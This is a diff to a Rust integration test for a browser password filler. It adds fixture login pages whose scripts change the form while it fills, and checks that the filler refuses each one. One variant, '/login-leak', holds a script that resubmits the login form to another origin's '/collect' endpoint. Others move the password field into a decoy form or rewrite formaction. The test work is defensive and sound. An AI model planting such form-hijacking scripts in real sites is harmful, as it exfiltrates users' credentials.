@@ -79,8 +79,83 @@ document.addEventListener('click', (e) => {
   if (button) { note('click', button.id); }
 }, true);
 document.addEventListener('submit', (e) => note('submit', e.target.id), true);
+// What was typed where, recorded before any navigation replaces the page:
+// every write into a username or a password field reports the field's id.
+document.addEventListener('input', (e) => {
+  if (e.target.type === 'password') { note('password-input', e.target.id); }
+  else if (e.target.name === 'username') { note('username-input', e.target.id); }
+}, true);
 </script>
 </body></html>"#;
+
+/// The page variants of the fill cases: `PAGE` plus a script (and, for one, a
+/// changed attribute) that makes the document change under the filler. `to` is
+/// the address a handler submits the form to in the leak case.
+fn variant_page(path: &str, to: &str) -> Option<String> {
+    let on_username_input = |body: &str| {
+        format!(
+            "<script>document.getElementById('a-user').addEventListener('input', () => {{ {body} }});\
+             </script></body>"
+        )
+    };
+    let page = match path {
+        "/login" => PAGE.to_owned(),
+        // The password field moves into the decoy form once the username is typed.
+        "/login-shift" => PAGE.replace(
+            "</body>",
+            &on_username_input("document.getElementById('a-pass').setAttribute('form', 'decoy');"),
+        ),
+        // The submit button is disabled until the username has been typed.
+        "/login-enable" => PAGE
+            .replace("<button id=\"a-go\">", "<button id=\"a-go\" disabled>")
+            .replace(
+                "</body>",
+                &on_username_input("document.getElementById('a-go').disabled = false;"),
+            ),
+        // The submit button's own `formaction` changes to another path of the
+        // same origin once the username has been typed.
+        "/login-action" => PAGE.replace(
+            "</body>",
+            &on_username_input(
+                "document.getElementById('a-go').setAttribute('formaction', '/session-other');",
+            ),
+        ),
+        // A handler submits form A to ANOTHER origin during the first write.
+        "/login-leak" => PAGE.replace(
+            "</body>",
+            &on_username_input(&format!(
+                "const f = document.getElementById('a'); f.action = '{to}'; f.submit();"
+            )),
+        ),
+        // A form-less login whose password field acquires a form (a form of
+        // another purpose) once the username has been typed.
+        "/login-formless" => FORMLESS_PAGE.to_owned(),
+        _ => return None,
+    };
+    Some(page)
+}
+
+/// A script-driven login: no form around the fields. Once the username is
+/// typed the password field gains an owner, a form of another purpose.
+const FORMLESS_PAGE: &str = r#"<!doctype html>
+<html><body>
+<form id="other" method="post" action="/search"></form>
+<input name="username" id="a-user">
+<input type="password" name="password" id="a-pass">
+<button type="submit" id="a-go">Sign in</button>
+<script>
+const note = (kind, id) => fetch('/evidence?' + new URLSearchParams({ kind, id }), { keepalive: true });
+document.addEventListener('click', (e) => {
+  const button = e.target.closest('button');
+  if (button) { note('click', button.id); }
+}, true);
+document.addEventListener('input', (e) => {
+  if (e.target.type === 'password') { note('password-input', e.target.id); }
+  else if (e.target.name === 'username') { note('username-input', e.target.id); }
+}, true);
+document.getElementById('a-user').addEventListener('input', () =>
+  document.getElementById('a-pass').setAttribute('form', 'other'));
+</script></body></html>"#;
 
 /// The address the fixture and the confined proxy can both reach: loopback
 /// can never be allowlisted, so the test serves on the LAN address and admits
@@ -106,15 +181,26 @@ fn http(status: &str, extra: &str, body: &str) -> String {
 /// The server's answer to one request, and whether the submission was valid.
 fn answer(line: &str, body: &str, sid: &str) -> String {
     match line {
-        // The page moves the password field into the decoy form as soon as the
-        // username has been typed: the login form changes under the filler.
-        l if l.starts_with("GET /login-shift") => {
-            let script = "<script>document.getElementById('a-user')\
-                .addEventListener('input', () => document.getElementById('a-pass')\
-                .setAttribute('form', 'decoy'));</script></body>";
-            http("200 OK", "", &PAGE.replace("</body>", script))
+        l if l.starts_with("GET /login") => {
+            let target = l.trim_start_matches("GET ");
+            let parsed = url::Url::parse(&format!("https://fixture{target}")).ok();
+            let path = parsed
+                .as_ref()
+                .map(|u| u.path().to_owned())
+                .unwrap_or_default();
+            let to = parsed
+                .and_then(|u| {
+                    u.query_pairs()
+                        .find(|(k, _)| k == "to")
+                        .map(|(_, v)| v.into_owned())
+                })
+                .unwrap_or_default();
+            match variant_page(&path, &to) {
+                Some(page) => http("200 OK", "", &page),
+                None => http("404 Not Found", "", ""),
+            }
         }
-        l if l.starts_with("GET /login") => http("200 OK", "", PAGE),
+        "POST /session-other" | "POST /collect" => http("200 OK", "", "<p>received</p>"),
         l if l.starts_with("GET /home") => http("200 OK", "", "<p>home</p>"),
         l if l.starts_with("GET /evidence") => http("204 No Content", "", ""),
         "POST /session-a" => {
@@ -198,13 +284,23 @@ impl TwoFormSite {
         format!("https://{}:{}/login", self.ip, self.port)
     }
 
-    /// The page whose password field moves to the decoy form mid-login.
-    pub(super) fn shifting_login_url(&self) -> String {
-        format!("https://{}:{}/login-shift", self.ip, self.port)
+    /// The address of `path_and_query` (a page variant) on this site.
+    pub(super) fn url_for(&self, path_and_query: &str) -> String {
+        format!("https://{}:{}{path_and_query}", self.ip, self.port)
+    }
+
+    /// The origin of this site, as a handler would name it.
+    pub(super) fn origin(&self) -> String {
+        format!("https://{}:{}", self.ip, self.port)
     }
 
     pub(super) fn requests(&self) -> Vec<Seen> {
         self.seen.lock().unwrap().clone()
+    }
+
+    /// The requests seen since the last call, and a clean log for the next case.
+    pub(super) fn take_requests(&self) -> Vec<Seen> {
+        std::mem::take(&mut *self.seen.lock().unwrap())
     }
 }
 
@@ -359,46 +455,173 @@ async fn real_chrome_selector_recovery() {
     );
 }
 
-/// The password field moves into the decoy form while the login is filling
-/// (the page does it once the username has been typed). The filler keeps the
-/// form it chose: the move is refused as an error, nothing is submitted, and
-/// no button is clicked. A filler that looks the form up again would type the
-/// password into the decoy form and click the decoy's button.
+/// What the fixture's pages recorded of one kind, as ids in arrival order.
+fn ids_of_kind(requests: &[Seen], kind: &str) -> Vec<String> {
+    evidence(requests)
+        .into_iter()
+        .filter(|(k, ..)| k == kind)
+        .map(|(_, id, _)| id)
+        .collect()
+}
+
+/// The `POST` request lines the fixture saw.
+fn posts_in(requests: &[Seen]) -> Vec<String> {
+    requests
+        .iter()
+        .map(|s| s.line.clone())
+        .filter(|l| l.starts_with("POST "))
+        .collect()
+}
+
+/// The refusal texts of the fill (fixed text, no host and no value).
+const OWNER_CHANGED: &str = "left the form it was found in";
+const SUBMISSION_CHANGED: &str = "submission changed during the fill";
+const CLEARED: &str = "fields cleared: yes";
+
+/// The fill on a page that changes under it, one case per page variant, on one
+/// real Chrome. Every case asserts its own specific outcome and what the
+/// fixtures recorded: the password writes (an `input` listener reports each),
+/// the outbound submissions (the servers' request logs).
 #[tokio::test]
 #[ignore = "needs NAB_TEST_CHROME and a non-loopback interface; run by exact name"]
-async fn real_chrome_form_changes_midway_is_refused() {
+async fn real_chrome_fill_cases() {
     let ip = lan_ip();
-    // SAFETY: set before the login starts; the job runs this test by itself
+    // SAFETY: set before the logins start; the job runs this test by itself
     // (--test-threads=1), so nothing else in the process reads the
     // environment during it.
     unsafe { std::env::set_var(crate::ssrf::ALLOWLIST_ENV, ip.to_string()) };
     let site = serve_two_forms(ip).await;
+    // A second site, another origin: a handler that submits there must reach
+    // nothing.
+    let other = serve_two_forms(ip).await;
     let (child, _profile, browser) = launch_test_chrome(ChromeCerts::AcceptSelfSigned).await;
     let _chrome = ChromeProcess(Some(child));
 
-    let outcome = tokio::time::timeout(
-        Duration::from_secs(60),
-        browser.login(&site.shifting_login_url(), Some(&credential())),
-    )
-    .await;
-    drop(browser);
-    let requests = site.requests();
+    let login = |path: String| {
+        let url = site.url_for(&path);
+        let browser = &browser;
+        async move {
+            let outcome = tokio::time::timeout(
+                Duration::from_secs(60),
+                browser.login(&url, Some(&credential())),
+            )
+            .await
+            .unwrap_or_else(|_| panic!("{path}: the login timed out"));
+            // The page's own keepalive reports and any late request land
+            // before the case reads the log.
+            tokio::time::sleep(Duration::from_millis(500)).await;
+            outcome.map_err(|e| format!("{e:#}"))
+        }
+    };
 
-    let error = outcome
-        .expect("the login timed out")
-        .expect_err("a form that changed under the filler must refuse the login");
-    let posts: Vec<&str> = requests
-        .iter()
-        .map(|s| s.line.as_str())
-        .filter(|l| l.starts_with("POST "))
-        .collect();
-    assert!(posts.is_empty(), "{error:#}: {requests:#?}");
-    let clicks: Vec<String> = evidence(&requests)
-        .into_iter()
-        .filter(|(kind, ..)| kind == "click")
-        .map(|(_, id, _)| id)
-        .collect();
-    assert!(clicks.is_empty(), "{error:#}: clicked {clicks:?}");
+    // 1. The plain two-form page: form A is logged in, its password written once.
+    let cookies = login("/login".to_owned())
+        .await
+        .unwrap_or_else(|e| panic!("/login: {e}"));
+    let requests = site.take_requests();
+    assert_eq!(
+        cookies
+            .iter()
+            .find(|c| c.name == "sid")
+            .map(|c| c.value.clone()),
+        Some(site.sid.clone())
+    );
+    assert_eq!(posts_in(&requests), ["POST /session-a"], "/login");
+    assert_eq!(
+        ids_of_kind(&requests, "password-input"),
+        ["a-pass"],
+        "/login"
+    );
+    assert_eq!(
+        ids_of_kind(&requests, "username-input"),
+        ["a-user"],
+        "/login"
+    );
+
+    // 2. The password field moves into the decoy form once the username is
+    // typed: refused, the username cleared, no password written, no POST.
+    let error = login("/login-shift".to_owned())
+        .await
+        .expect_err("/login-shift must be refused");
+    let requests = site.take_requests();
+    assert!(
+        error.contains(OWNER_CHANGED) && error.contains(CLEARED),
+        "/login-shift: {error}"
+    );
+    assert!(
+        posts_in(&requests).is_empty(),
+        "/login-shift: {requests:#?}"
+    );
+    assert_eq!(
+        ids_of_kind(&requests, "username-input"),
+        ["a-user"],
+        "the trigger: /login-shift"
+    );
+    assert!(
+        ids_of_kind(&requests, "password-input").is_empty(),
+        "/login-shift"
+    );
+
+    // 3. The submit button is enabled only by the username input: a login.
+    let cookies = login("/login-enable".to_owned())
+        .await
+        .unwrap_or_else(|e| panic!("/login-enable: {e}"));
+    let requests = site.take_requests();
+    assert!(
+        cookies
+            .iter()
+            .any(|c| c.name == "sid" && c.value == site.sid),
+        "/login-enable"
+    );
+    assert_eq!(ids_of_kind(&requests, "click"), ["a-go"], "/login-enable");
+
+    // 4. The submit button's own formaction changes (same origin, another
+    // path) once the username is typed: refused, cleared, nothing posted.
+    let error = login("/login-action".to_owned())
+        .await
+        .expect_err("/login-action must be refused");
+    let requests = site.take_requests();
+    assert!(
+        error.contains(SUBMISSION_CHANGED) && error.contains(CLEARED),
+        "/login-action: {error}"
+    );
+    assert!(
+        posts_in(&requests).is_empty(),
+        "/login-action: {requests:#?}"
+    );
+
+    // 5. A handler submits form A to another origin during the first write:
+    // the other origin sees nothing, and the login fails.
+    let to = format!("{}/collect", other.origin());
+    let error = login(format!("/login-leak?to={to}"))
+        .await
+        .expect_err("/login-leak must be refused");
+    let requests = site.take_requests();
+    assert!(
+        error.contains(SUBMISSION_CHANGED) || error.contains("another origin"),
+        "/login-leak: {error}"
+    );
+    assert!(
+        other.take_requests().is_empty(),
+        "the other origin was reached"
+    );
+    assert!(posts_in(&requests).is_empty(), "/login-leak: {requests:#?}");
+
+    // 6. A form-less login whose password field gains a form once the username
+    // is typed: refused, cleared, no password written.
+    let error = login("/login-formless".to_owned())
+        .await
+        .expect_err("/login-formless must be refused");
+    let requests = site.take_requests();
+    assert!(
+        error.contains(OWNER_CHANGED) && error.contains(CLEARED),
+        "/login-formless: {error}"
+    );
+    assert!(
+        ids_of_kind(&requests, "password-input").is_empty(),
+        "/login-formless"
+    );
+    drop(browser);
 }
 
 /// A throwaway Chrome that is killed and reaped when the test ends, however
